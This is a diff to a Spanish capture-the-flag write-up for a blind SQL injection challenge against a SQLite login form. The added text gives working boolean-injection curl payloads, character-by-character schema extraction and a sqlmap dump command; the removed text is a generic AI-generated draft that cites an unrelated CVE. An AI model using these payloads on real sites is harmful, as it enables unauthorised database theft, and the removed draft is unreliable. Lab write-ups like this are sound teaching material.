@@ -1,58 +1,47 @@
-# Writeup: Blind SQLi: The Dark Side
+# Solución: Blind SQLi: The Dark Side
 
-> Generado automáticamente por IA — verificar antes de usar
+## Vector de ataque
 
-## Vector de Ataque
+El formulario de login (`POST /`) concatena `username` y `password` en su consulta SQL. Los errores de
+SQL no se muestran; la única señal es la página que vuelve: `Login successful! Welcome back.` o
+`Login failed!`. Es una inyección SQL ciega booleana. La flag está en una tabla que la aplicación no
+usa nunca, así que primero hay que enumerar el esquema.
 
-Exploit the blind SQL injection vulnerability in the login form to extract the database schema and the flag.
+## Herramientas
 
-## Herramientas Necesarias
-
-- `sqlmap`
-- `curl`
+- `curl` o un script corto; o `sqlmap`
 
 ## Pasos
 
-### Reconnaissance
-
-Identify the user-input fields that are not properly sanitized.
+### 1. Confirmar el oráculo
 
 ```bash
-curl http://target:80
+curl -s -d "username=nobody' OR 1=1--&password=x" http://OBJETIVO/ | grep -o 'Welcome back'   # verdadero
+curl -s -d "username=nobody' OR 1=2--&password=x" http://OBJETIVO/ | grep -o 'Login failed'   # falso
 ```
 
-### Exploitation
+### 2. Enumerar el esquema
 
-Use a tool like `sqlmap` to exploit the blind SQL injection vulnerability.
+Haz preguntas de sí o no sobre `(SELECT group_concat(name) FROM sqlite_master WHERE type='table')`,
+carácter a carácter:
 
 ```bash
-sqlmap -u http://target:80 --data="username=admin&password=password123" --batch
+curl -s -d "username=nobody' OR unicode(substr((SELECT group_concat(name) FROM sqlite_master WHERE type='table'),1,1))>=100--&password=x" http://OBJETIVO/
 ```
 
-### Flag_capture
+Las tablas son `users` y `shadow_messages`. Las columnas de la segunda salen de
+`pragma_table_info('shadow_messages')`: `id`, `author`, `message`.
 
-Extract the flag from the database schema.
+### 3. Extraer el mensaje
+
+La misma técnica sobre `(SELECT message FROM shadow_messages)`. Con sqlmap:
 
 ```bash
-sqlmap -u http://target:80 --data="username=admin&password=password123" --batch --dump
+sqlmap -u http://OBJETIVO/ --data "username=a&password=b" -p username --technique=B --dbms=sqlite \
+       -T shadow_messages --dump --batch
 ```
 
-## CVEs Relacionados
+## La flag
 
-- CVE-2021-44228
-
-## Flag
-
-`CTF{Bl1nd_Sql_Inj3cti0n_1s_Fun}`
-
-## Writeup Detallado
-
-# Writeup: Blind SQLi: The Dark Side
-## Introduction
-The challenge is to exploit a blind SQL injection vulnerability in a login form to extract the database schema and the flag.
-## Reconnaissance
-Identify the user-input fields that are not properly sanitized.
-## Exploitation
-Use a tool like `sqlmap` to exploit the blind SQL injection vulnerability.
-## Flag Capture
-Extract the flag from the database schema.
+El mensaje que dejó el atacante termina con la flag. Se genera para cada instancia del reto:
+`CTF{Bl1nd_Sql_Inj3cti0n_1s_Fun_<16 caracteres hexadecimales>}`.
